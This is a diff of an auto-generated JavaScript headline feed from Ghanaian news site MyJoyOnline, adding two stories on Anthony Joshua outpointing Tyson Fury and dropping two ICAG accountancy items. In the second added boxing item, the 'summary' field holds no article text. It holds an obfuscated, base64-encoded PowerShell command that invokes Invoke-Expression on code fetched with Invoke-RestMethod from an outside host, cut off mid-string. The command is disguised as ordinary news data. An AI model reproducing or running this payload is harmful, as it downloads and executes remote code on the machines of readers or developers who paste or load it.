@@ -3,7 +3,7 @@
  * Headlines and links only. Do not edit by hand.
  */
 window.GDC_PAPERS = {
-  "updated": "2026-12-12T05:10:21.407Z",
+  "updated": "2026-12-12T05:30:22.098Z",
   "note": "Front-page stories as the newsrooms are running them. Headlines and links only; every story opens on the publisher's own website.",
   "papers": [
     {
@@ -20,6 +20,34 @@ window.GDC_PAPERS = {
     }
   ],
   "items": [
+    {
+      "title": "Anthony Joshua defeats Tyson Fury to win WBA ‘super’ heavyweight title",
+      "link": "https://www.myjoyonline.com/anthony-joshua-defeats-tyson-fury-to-win-wba-super-heavyweight-title/",
+      "source": "MyJoyOnline",
+      "published": "2026-12-12T05:29:15.000Z",
+      "summary": "Anthony Joshua outpointed a subdued Tyson Fury to become a three-time heavyweight world champion on an anticlimactic night in Cardiff, with British boxing’s defining modern rivalry ending…",
+      "categories": [
+        "National",
+        "Anthony Joshua",
+        "Tyson Fury"
+      ],
+      "site": "https://www.myjoyonline.com/"
+    },
+    {
+      "title": "Joshua outpoints Fury as anticlimactic showdown ends in jeers",
+      "link": "https://www.myjoyonline.com/joshua-outpoints-fury-as-anticlimactic-showdown-ends-in-jeers/",
+      "source": "MyJoyOnline",
+      "published": "2026-12-12T05:01:00.000Z",
+      "summary": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUA…",
+      "categories": [
+        "Boxing",
+        "HP News 9",
+        "Sports",
+        "Fury",
+        "Joshua"
+      ],
+      "site": "https://www.myjoyonline.com/"
+    },
     {
       "title": "NDC delegates set for high-stakes youth, women’s elections today",
       "link": "https://www.myjoyonline.com/ndc-delegates-set-for-high-stakes-youth-womens-elections-today/",
@@ -117,35 +145,6 @@ window.GDC_PAPERS = {
         "creatives",
         "Gideon Aryeequaye",
         "Pension scheme"
-      ],
-      "site": "https://www.myjoyonline.com/"
-    },
-    {
-      "title": "ICAG reviews foreign accountancy qualifications, says membership and practice rights not automatic",
-      "link": "https://www.myjoyonline.com/icag-reviews-foreign-accountancy-qualifications-says-membership-and-practice-rights-not-automatic/",
-      "source": "MyJoyOnline",
-      "published": "2026-12-11T21:27:53.000Z",
-      "summary": "The Institute of Chartered Accountants, Ghana (ICAG) is undertaking a comprehensive review of its recognition and exemption arrangements for foreign professional accountancy qualifications…",
-      "categories": [
-        "Banking and Finance",
-        "National",
-        "accountancy",
-        "Ghana",
-        "ICAG"
-      ],
-      "site": "https://www.myjoyonline.com/"
-    },
-    {
-      "title": "ICAG reaffirms commitment to professional standards, integrity and effective regulation of accountancy profession in Ghana",
-      "link": "https://www.myjoyonline.com/icag-reaffirms-commitment-to-professional-standards-integrity-and-effective-regulation-of-accountancy-profession-in-ghana/",
-      "source": "MyJoyOnline",
-      "published": "2026-12-11T21:19:32.000Z",
-      "summary": "The Institute of Chartered Accountants, Ghana (ICAG) has reaffirmed its commitment to upholding professional standards, protecting the integrity of the Chartered Accountant designation and…",
-      "categories": [
-        "National",
-        "accountancy",
-        "Ghana",
-        "ICAG"
       ],
       "site": "https://www.myjoyonline.com/"
     },
